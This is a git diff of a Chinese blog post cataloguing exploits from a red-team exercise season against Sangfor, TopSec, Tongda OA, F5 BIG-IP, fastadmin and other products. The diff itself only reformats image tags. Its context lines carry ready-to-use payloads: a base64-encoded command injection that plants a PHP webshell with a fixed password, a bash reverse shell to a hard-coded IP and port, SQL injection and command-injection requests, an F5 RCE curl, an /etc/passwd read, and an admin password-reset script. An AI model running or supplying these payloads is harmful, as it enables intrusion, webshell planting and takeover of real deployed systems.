@@ -26,7 +26,9 @@ tags:
 
 * 执行[https://10.20.10.10/ha_request.php?action=install&ipaddr=10.20.10.11&node_id=1${IFS}|`echo${IFS}"ZWNobyAnPD9waHAgQGV2YWwoJF9SRVFVRVNUWzEwMDg2XSk7Pz4nPj4vdmFyL3d3dy9zaHRlcm0vcmVzb3VyY2VzL3FyY29kZS9sYmo3Ny5waHAK"|base64${IFS}-d|bash`|${IFS}|echo${IFS}](https://10.20.10.10/ha_request.php?action=install&ipaddr=10.20.10.11&node_id=1${IFS}|`echo${IFS}"ZWNobyAnPD9waHAgQGV2YWwoJF9SRVFVRVNUWzEwMDg2XSk7Pz4nPj4vdmFyL3d3dy9zaHRlcm0vcmVzb3VyY2VzL3FyY29kZS9sYmo3Ny5waHAK"|base64${IFS}-d|bash`|${IFS}|echo${IFS})链接即可getshell，执行成功后，生成PHP一句话马`/var/www/shterm/resources/qrcode/lbj77.php`密码`10086`。
 
-![](/img/HW-Vuln/HW1.png)
+<center>
+    <img src="/img/HW-Vuln/HW1.png" width="850">
+</center>
 
 * 访问地址为`https://10.20.10.10/shterm/resources/qrcode/lbj77.php`(密码`10086`)
 
@@ -40,7 +42,9 @@ POST /shterm/listener/tui_update.php
 a=["t';import os;os.popen('whoami')#"]
 ```
 
-![](/img/HW-Vuln/HW2.png)
+<center>
+    <img src="/img/HW-Vuln/HW2.png" width="850">
+</center>
 
 ### 天融信 TopApp-LB 负载均衡系统SQL注入漏洞
 
@@ -61,7 +65,9 @@ Content-Type: application/x-www-form-urlencoded
 t=l&e=0&s=t&l=1&vid=1+union select 1,2,3,4,5,6,7,8,9,substr('a',1,1),11,12,13,14,15,16,17,18,19,20,21,22-- +&gid=0&lmt=10&o=r_Speed&asc=false&p=8&lipf=&lipt=&ripf=&ript=&dscp=&proto=&lpf=&lpt=&rpf=&rpt=@。。
 ```
 
-![](/img/HW-Vuln/HW3.png)
+<center>
+    <img src="/img/HW-Vuln/HW3.png" width="850">
+</center>
 
 #### NO.2
 
@@ -75,7 +81,9 @@ t=l&e=0&s=t&l=1&vid=1+union select 1,2,3,4,5,6,7,8,9,substr('a',1,1),11,12,13,14
 
 用户名: `; ping 9928e5.dnslog.info; echo`，密码任意
 
-![](/img/HW-Vuln/HW4.png)
+<center>
+    <img src="/img/HW-Vuln/HW4.png" width="850">
+</center>
 
 ### 用友 GRP-u8 注入
 
@@ -122,7 +130,9 @@ cVer=9.8.0&dp=<?xml version="1.0" encoding="GB2312"?>
     </R9PACKET>
 ```
 
-![](/img/HW-Vuln/HW5.png)
+<center>
+    <img src="/img/HW-Vuln/HW5.png" width="850">
+</center>
 
 ### 绿盟 UTS 综合威胁探针管理员任意登录
 
@@ -138,19 +148,29 @@ cVer=9.8.0&dp=<?xml version="1.0" encoding="GB2312"?>
 
 #### 实际案例
 
-![](/img/HW-Vuln/HW6.png)
+<center>
+    <img src="/img/HW-Vuln/HW6.png" width="850">
+</center>
 
 对响应包进行修改，将false更改为true的时候可以泄露管理用户的md5值密码：
 
-![](/img/HW-Vuln/HW7.png)
+<center>
+    <img src="/img/HW-Vuln/HW7.png" width="850">
+</center>
 
-![](/img/HW-Vuln/HW8.png)
+<center>
+    <img src="/img/HW-Vuln/HW8.png" width="850">
+</center>
 
 利用取得的md5值去登录页面：
 
-![](/img/HW-Vuln/HW9.png)
+<center>
+    <img src="/img/HW-Vuln/HW9.png" width="850">
+</center>
 
-![](/img/HW-Vuln/HW10.png)
+<center>
+    <img src="/img/HW-Vuln/HW10.png" width="850">
+</center>
 
 ### 天融信数据防泄漏系统越权修改管理员密码
 
@@ -174,7 +194,9 @@ fofa指纹：`title="SANGFOR终端检测响应平台"`。
 
 漏洞利用方法：`https://xxx.xxx.xxx/tool/log/c.php?strip_slashes=system&host=whoami`。
 
-![](/img/HW-Vuln/HW11.png)
+<center>
+    <img src="/img/HW-Vuln/HW11.png" width="850">
+</center>
 
 网上已经放出批量利用方法了，如[https://github.com/A2gel/sangfor-edr-exploit](https://github.com/A2gel/sangfor-edr-exploit)。
 
@@ -187,9 +209,13 @@ post /api/edr/sanforinter/v2/cssp/slog_client?token=ssskbkds HTTP/1.1
 {"params":"w=123\"'1234123'\"|bash -i >/dev/tcp/167.179.118.219/8899 0>&1"}
 ```
 
-![](/img/HW-Vuln/HW12.png)
+<center>
+    <img src="/img/HW-Vuln/HW12.png" width="850">
+</center>
 
-![](/img/HW-Vuln/HW13.png)
+<center>
+    <img src="/img/HW-Vuln/HW13.png" width="850">
+</center>
 
 ### 联软科技产品存在任意文件上传和命令执行漏洞
 
@@ -243,7 +269,9 @@ Upgrade-Insecure-Requests: 1
 formids=11111111111)))%0a%0d%0a%0d%0a%0d%0a%0d%0a%0d%0a%0d%0a%0d%0a%0d%0a%0d%0a%0d%0a%0d%0a%0 d%0a%0d%0a%0
 ```
 
-![](/img/HW-Vuln/HW14.png)
+<center>
+    <img src="/img/HW-Vuln/HW14.png" width="850">
+</center>
 
 ### 深信服 VPN 远程代码执行
 
@@ -351,21 +379,29 @@ POST /dolphinscheduler/users/update
 id=1&userName=admin&userPassword=Password1!&tenantId=1&email=sdluser%40sdluser.sdluser&phone=
 ```
 
-![](/img/HW-Vuln/HW15.png)
+<center>
+    <img src="/img/HW-Vuln/HW15.png" width="850">
+</center>
 
 利用漏洞需要登录权限，提供一组默认密码。该漏洞存在于数据源中心未限制添加的jdbc连接参数,从而实现JDBC客户端反序列化。
 
 1、登录到面板 -> 数据源中心。
 
-![](/img/HW-Vuln/HW16.png)
+<center>
+    <img src="/img/HW-Vuln/HW16.png" width="850">
+</center>
 
 2、jdbc连接参数就是主角，这里没有限制任意类型的连接串参数。
 
-![](/img/HW-Vuln/HW17.png)
+<center>
+    <img src="/img/HW-Vuln/HW17.png" width="850">
+</center>
 
 3、将以下数据添加到jdbc连接参数中，就可以直接触发。
 
-![](/img/HW-Vuln/HW18.png)
+<center>
+    <img src="/img/HW-Vuln/HW18.png" width="850">
+</center>
 
 [关于MySQL JDBC客户端反序列化漏洞的相关参考](https://www.anquanke.com/post/id/203086)。
 
@@ -383,7 +419,9 @@ id=1&userName=admin&userPassword=Password1!&tenantId=1&email=sdluser%40sdluser.s
 
 利用条件就只需要把php恶意文件上传（oss不算!）到服务器。通过`/x.txt/x.php`方式访问上传的图片地址就解析了php代码。
 
-![](/img/HW-Vuln/HW19.png)
+<center>
+    <img src="/img/HW-Vuln/HW19.png" width="850">
+</center>
 
 ### Apache Cocoon XML注入 [CVE-2020-11991]
 
@@ -408,7 +446,9 @@ id=1&userName=admin&userPassword=Password1!&tenantId=1&email=sdluser%40sdluser.s
 
 ```
 
-![](/img/HW-Vuln/HW20.png)
+<center>
+    <img src="/img/HW-Vuln/HW20.png" width="850">
+</center>
 
 ### Horde Groupware Webmail Edition 远程命令执行
 
@@ -420,7 +460,9 @@ id=1&userName=admin&userPassword=Password1!&tenantId=1&email=sdluser%40sdluser.s
 
 * 2、访问`/general/login_code_scan.php`提交 post 参数：`uid=1&codeuid={9E908086-342B-2A87-B0E9-E573E226302A}`
 
-![](/img/HW-Vuln/HW21.png)
+<center>
+    <img src="/img/HW-Vuln/HW21.png" width="850">
+</center>
 
 * 3、最后访问`/ispirit/login_code_check.php?codeuid=xxx`，这样`$_SESSION`里就有了登录的信息了。
 
@@ -434,7 +476,9 @@ id=1&userName=admin&userPassword=Password1!&tenantId=1&email=sdluser%40sdluser.s
 
 * 1、添加一个mysql用户：`grant all privileges ON mysql.* TO 'ateam666'@'%' IDENTIFIED BY 'abcABC@123' WITH GRANT OPTION`
 
-![](/img/HW-Vuln/HW22.png)
+<center>
+    <img src="/img/HW-Vuln/HW22.png" width="850">
+</center>
 
 * 2、给创建的ateam666账户添加mysql权限
 
@@ -450,7 +494,9 @@ UPDATE `mysql`.`user` SET `Password` = '*DE0742FA79F6754E99FDB9C8D2911226A5A9051
 
 ### Wordpress File-manager 插件任意文件上传
 
-![](/img/HW-Vuln/HW23.png)
+<center>
+    <img src="/img/HW-Vuln/HW23.png" width="850">
+</center>
 
 成功上传后文件访问路径：`/wordpress/wp-content/plugins/wp-file-manager/lib/files/shell.php`
 
@@ -458,11 +504,15 @@ UPDATE `mysql`.`user` SET `Password` = '*DE0742FA79F6754E99FDB9C8D2911226A5A9051
 
 漏洞非常鸡肋需要登录后台，受影响版本为Pligg2.0.3。
 
-![](/img/HW-Vuln/HW24.png)
+<center>
+    <img src="/img/HW-Vuln/HW24.png" width="850">
+</center>
 
 模版编辑器功能可以编辑任意文件内容，在文件中加入恶意代码导致代码执行。
 
-![](/img/HW-Vuln/HW25.png)
+<center>
+    <img src="/img/HW-Vuln/HW25.png" width="850">
+</center>
 
 ### ZeroLogon接管域控权限漏洞 [CVE-2020-1472]
 
@@ -500,13 +550,17 @@ POST /admin.html?s=admin/api.Update/node
 rules=%5B%22.%2F%22%5D
 ```
 
-![](/img/HW-Vuln/HW26.png)
+<center>
+    <img src="/img/HW-Vuln/HW26.png" width="850">
+</center>
 
 文件读取，后面那一串是UTF8字符串加密后的结果。计算方式在Update.php中的加密函数。
 
 `/admin.html?s=admin/api.Update/get/encode/34392q302x2r1b37382p382x2r1b1a1a1b1a1a1b2r33322u2x2v1b2s2p382p2q2p372t0y342w34`
 
-![](/img/HW-Vuln/HW27.png)
+<center>
+    <img src="/img/HW-Vuln/HW27.png" width="850">
+</center>
 
 ### SharePoint远程代码执行 [CVE-2020-1181]
 
@@ -534,9 +588,13 @@ data=r',username=TARGET_USERNAME,ip=127.0.0.1,grpid=1,pripsw=suiyi,newpsw=TARGET
 print myRC4(data,key)
 ```
 
-![](/img/HW-Vuln/HW28.png)
+<center>
+    <img src="/img/HW-Vuln/HW28.png" width="850">
+</center>
 
-![](/img/HW-Vuln/HW29.png)
+<center>
+    <img src="/img/HW-Vuln/HW29.png" width="850">
+</center>
 
 len为脚本计算后的结果。
 
@@ -550,7 +608,9 @@ https://<PATH>/por/changetelnum.csp?apiversion=1
 newtel=TARGET_PHONE&sessReq=clusterd&username=TARGET_USERNAME&grpid=0&sessid=0&ip=127.0.0.1
 ```
 
-![](/img/HW-Vuln/HW30.png)
+<center>
+    <img src="/img/HW-Vuln/HW30.png" width="850">
+</center>
 
 ### 通达OA v11.6 版本RCE漏洞
 
@@ -574,15 +634,23 @@ newtel=TARGET_PHONE&sessReq=clusterd&username=TARGET_USERNAME&grpid=0&sessid=0&i
 
 远程命令执行RCE：`curl -v -k 'https://[F5 Host]/tmui/login.jsp/..;/tmui/locallb/workspace/tmshCmd.jsp?command=list+auth+user+admin'`
 
-![](/img/HW-Vuln/HW31.png)
+<center>
+    <img src="/img/HW-Vuln/HW31.png" width="850">
+</center>
 
-![](/img/HW-Vuln/HW32.png)
+<center>
+    <img src="/img/HW-Vuln/HW32.png" width="850">
+</center>
 
-![](/img/HW-Vuln/HW33.png)
+<center>
+    <img src="/img/HW-Vuln/HW33.png" width="850">
+</center>
 
 文件包含漏洞：`https://<IP>/tmui/login.jsp/..;/tmui/locallb/workspace/fileRead.jsp?fileName=/etc/passwd`
 
-![](/img/HW-Vuln/HW34.png)
+<center>
+    <img src="/img/HW-Vuln/HW34.png" width="850">
+</center>
 
 ### fastadmin 前台 getshell + csrf + xss
 
@@ -590,15 +658,21 @@ newtel=TARGET_PHONE&sessReq=clusterd&username=TARGET_USERNAME&grpid=0&sessid=0&i
 
 需要开启会员中心功能为利用前提条件。登陆会员中心，在个人资料页面中修改个人头像：
 
-![](/img/HW-Vuln/HW35.png)
+<center>
+    <img src="/img/HW-Vuln/HW35.png" width="850">
+</center>
 
 抓包后修改图片数据（满足图片头格式即可）：
 
-![](/img/HW-Vuln/HW36.png)
+<center>
+    <img src="/img/HW-Vuln/HW36.png" width="850">
+</center>
 
 记录下路径后，成功getshell：
 
-![](/img/HW-Vuln/HW37.png)
+<center>
+    <img src="/img/HW-Vuln/HW37.png" width="850">
+</center>
 
 #### NO.2
 
@@ -623,7 +697,9 @@ Cookie: PHPSESSID=ou6fjfn717lu02rfm9saqguca4; uid=3; token=f824ac8c-ac7b-4979-a8
 row%5Btype%5D=default&row%5Bpid%5D=0&row%5Bname%5D=%3Cscript%3Ealert(1)%3C%2Fscript%3E&row%5Bnickname%5D=123&row%5Bimage%5D=1&row%5Bkeywords%5D=123&row%5Bde
 ```
 
-![](/img/HW-Vuln/HW38.png)
+<center>
+    <img src="/img/HW-Vuln/HW38.png" width="850">
+</center>
 
 #### NO.3
 
